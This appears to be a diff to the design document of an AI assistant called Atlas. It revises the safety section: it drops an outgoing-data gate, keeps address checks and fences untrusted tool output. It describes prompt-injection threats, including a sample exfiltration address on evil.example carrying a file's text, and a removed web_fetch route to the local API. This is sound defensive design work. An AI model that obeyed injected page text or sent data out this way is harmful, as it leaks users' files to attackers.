@@ -497,13 +497,12 @@ indexing never OCRs everything.
 
 ## Safety
 
-**Guardrails are code, at four places.** Input: every tool result with outside
+**Guardrails are code, at three places.** Input: every tool result with outside
 text is fenced (`<untrusted source=...>`), and text addressed to the assistant
-taints the chat and shows a notice. Action: `ToolPolicy`. Egress: one gate for
-everything that leaves the machine (shape, a budget once tainted, no 12-word run
-copied from the chat's documents). Output: figures need a source. No model
-judges anything, so no rail adds latency. Measured: 0 leaks in 12 injection and
-exfiltration runs.
+taints the chat and shows a notice. Action: `ToolPolicy`. Output: figures need a
+source. No model judges anything, so no rail adds latency. 0 leaks in 12 injection
+and exfiltration runs, measured with the outgoing gate since removed ("Outgoing
+checks: addresses only"); not measured again without it.
 
 **One permission grid for every tool.** What a call touches is worked out once
 (`safety/effects.py`: each path, placed as the tool places it, with read, create,
@@ -530,7 +529,7 @@ approval. The agent cannot install anything.
 
 **Web access is through Exa, never fetched from this machine.** `web_fetch`
 could have a page make the model call Atlas's own API on 127.0.0.1; it is
-removed. Queries and addresses that carry a path or a long number are refused.
+removed. Addresses that carry a path or a long number are refused.
 
 **The extension's token opens only the panel's routes, in a header.** Measuring
 Edge found any installed extension could read every chat without it. Pairing is
@@ -691,3 +690,17 @@ What stays: no file path, long number or address carrying either in anything
 sent out (`egress.Shape`), and the taint rule that changes outside the
 workspace ask after outside content.
 
+## Outgoing checks: addresses only (2026-12-22)
+
+Replaces "Egress: shape only". The gate (`egress.py`) and the checks on search
+queries and `read_url` questions are gone. A query goes to Exa, not to whoever
+wrote a page, so a page gains little by steering one, and the checks refused
+honest searches (an ISBN, an error message with a path in it). Skills and MCP
+servers are the user's to install, and MCP tools ask by default.
+
+An address is different: a page can have the model read a file and then open
+`https://evil.example/?d=<its text>`, no shell needed. So `web.carried` stays, for
+`read_url` and for PDF links, which this machine downloads itself: no file path,
+no long number after the `?`, at most 500 characters. It is partial: a short
+piece of plain text in an address gets through. The input fence and taint are the
+main defence.
